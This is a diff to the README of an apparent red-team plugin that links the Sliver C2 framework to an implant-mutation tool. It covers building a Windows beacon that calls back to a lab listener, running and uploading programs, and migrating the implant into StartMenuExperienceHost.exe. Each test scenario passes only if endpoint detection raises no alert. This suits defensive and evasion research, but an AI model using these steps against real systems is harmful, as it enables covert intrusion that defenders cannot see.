@@ -9,8 +9,8 @@ Sliver Framework integration plugin for MutaGen-ICE, targeting an HTTP(S)
 | --- | --- |
 | `agent_compile.py` | Rebuilds a candidate Sliver external builder from the worktree and generates a beacon through the running server. |
 | `sliver_builder.go` | One-shot Go external builder compiled inside the candidate Sliver tree; compiles the beacon from the candidate's embedded `implant.FS`. |
-| `callback.py` | `sliver` callback plugin: drives `sliver-client mcp` and calls `list_sessions_and_beacons` for `functionality_check`. |
-| `config.json` | Example MutaGen-ICE project config for `~/repos/sliver`, HTTP listener on `192.168.88.13:8080`, beacon interval 5s. |
+| `callback.py` | `sliver` callback plugin: drives `sliver-client mcp` and calls `list_sessions_and_beacons` for `functionality_check`, and runs Sliver console commands via `sliver-client console --rc` for `c2_scenarios`. |
+| `config.json` | Example MutaGen-ICE project config for `~/repos/sliver`, HTTP listener on `192.168.88.13:8080`, beacon interval 1s with 1s jitter. |
 | `interfacing.md` | Notes on the Sliver external-builder/MCP interaction and setup. |
 
 ## How it works
@@ -51,7 +51,7 @@ plugin/sliver/agent_compile.py \
   --config ~/.sliver-client/configs/mutagen.cfg \
   --assets-dir ~/repos/sliver/server/assets/fs \
   --http "192.168.88.13:8080?force-http=true" \
-  --os windows --arch amd64 --seconds 5 \
+  --os windows --arch amd64 --seconds 1 --jitter 1 \
   --out dist/beacon.exe
 ```
 
@@ -100,6 +100,8 @@ manage the process; logs are written to `<work_dir>/c2/`.
 | `config` | `~/.sliver-client/configs/mutagen.cfg` | Sliver operator config JSON. Aliases: `config_path`, `operator_config`. Env: `SLIVER_OPERATOR_CONFIG`. |
 | `client_root_dir` | unset | Optional `SLIVER_CLIENT_ROOT_DIR` for the MCP subprocess. |
 | `request_timeout_s` | `20` | MCP JSON-RPC request timeout. |
+| `upload_dir` | `C:\Windows\Temp` | Remote directory used by `run` to place uploaded local programs. Aliases: `remote_upload_dir`. Env: `SLIVER_UPLOAD_DIR`. |
+| `shell` | `cmd.exe` | Shell interpreter used when `shell` runs through the execute RPC (beacon targets). Aliases: `shell_interpreter`. Env: `SLIVER_SHELL`. |
 | `timeout_s` | `30` | How long to wait for a new callback after execution. |
 | `poll_interval_s` | `1` | Polling interval. |
 
@@ -109,13 +111,65 @@ and calls the `list_sessions_and_beacons` tool. Returned sessions and beacons
 `kind` field (`session` or `beacon`). The MCP tool does not expose encryption
 keys or listener secrets.
 
+## Scenarios
+
+Configured in `plugin/sliver/config.json` under `c2_scenarios`. Scenario
+`commands` use Sliver console syntax and are executed through
+`sliver-client --config <cfg> console --rc <script>` with `use <callback-id>`.
+Beacon commands are asynchronous: the plugin parses the `Tasked beacon ...`
+task ID from the console output and polls `tasks fetch <task-id>` until the task
+completes. Session commands return their output directly from the console.
+Sliver beacons check in on their configured interval plus jitter (the example
+beacon uses a 1s interval and 1s jitter), so per-command timeouts in
+`config.json` are generous enough to cover a worst-case check-in window per
+task (90s local, 120s remote/migrate) and `runtime_s` keeps the beacon alive
+for the full scenario.
+
+| Scenario command | Notes |
+| --- | --- |
+| `shell <command...>` | Runs `<command>` in an interactive Sliver shell tunnel for sessions, appending a completion marker and exiting the shell afterwards. For beacons (where Sliver's `shell` command is session-only) the command is run through the configured shell interpreter via `execute` (default `cmd.exe /c <command>`). |
+| `execute <program> [options] [-- args...]` | Runs Sliver's `execute` command on the target. Supports `-f <program>` as an alias for a positional program path and Sliver execute flags (`--hidden`, `--token`, `--background`, `--env`, ...). Returns the target stdout. |
+| `run <local-file> [args...]` | Uploads `<local-file>` to `<upload_dir>/<basename>` with `upload -o` and executes the remote path with `execute`, returning the executed program's output. |
+| `migrate <pid\|process-name> [options]` | Migrates the implant with `migrate -p <pid>` or `migrate -n <name>` (also accepts `-p/--pid`, `-n/--process-name`, `--name`, `-N`, `-t/--timeout`, `--shellcode-encoder`). Uses `--shellcode-encoder none` unless specified to avoid the interactive encoder prompt. |
+
+### Local program execution (`local_program_execution`)
+
+1. `shell tasklist.exe` — runs `tasklist.exe` through the Sliver shell path.
+2. `execute tasklist.exe` — runs `tasklist.exe` directly through Sliver's
+   `execute` RPC.
+
+Expectation: command output contains `Image Name` and `tasklist.exe`, and
+DetonatorAgent reports no EDR alerts during the full scenario runtime. Command
+success is only a precondition; alerts emitted during or shortly after execution
+fail the scenario.
+
+### Remote program execution (`remote_program_execution`)
+
+1. `run /home/dobin/repos/Mutagen-ICE/data/exe/hello.exe` — uploads the shared
+   mingw hello-world PE (`data/exe/hello.exe`, source in `data/exe/hello.c`) to
+   the target and runs it through Sliver `execute`.
+
+Expectation: command output contains `hello world from mingw`, and
+DetonatorAgent reports no EDR alerts during the full scenario runtime. Command
+success is only a precondition; alerts emitted during or shortly after execution
+fail the scenario.
+
+### Migrate (`migrate`)
+
+1. `migrate StartMenuExperienceHost.exe` — migrates the Sliver implant into
+   `StartMenuExperienceHost.exe` (`migrate -n StartMenuExperienceHost.exe
+   --shellcode-encoder none`).
+
+Expectation: command output contains `Successfully migrated to`, and
+DetonatorAgent reports no EDR alerts during the full scenario runtime.
+
 ## Example config
 
 `config.json` uses:
 - direct existing repo `/home/dobin/repos/sliver` (no 1.8 GB copy),
 - work tree `.mutagen/sliver/`,
 - listener address `192.168.88.13:8080?force-http=true`,
-- beacon: windows/amd64, 5s interval, 30s jitter, `dist/beacon.exe`,
+- beacon: windows/amd64, 1s interval, 1s jitter, `dist/beacon.exe`,
 - callback detection over `/home/dobin/.sliver-client/configs/mutagen.cfg`.
 
 Run with:
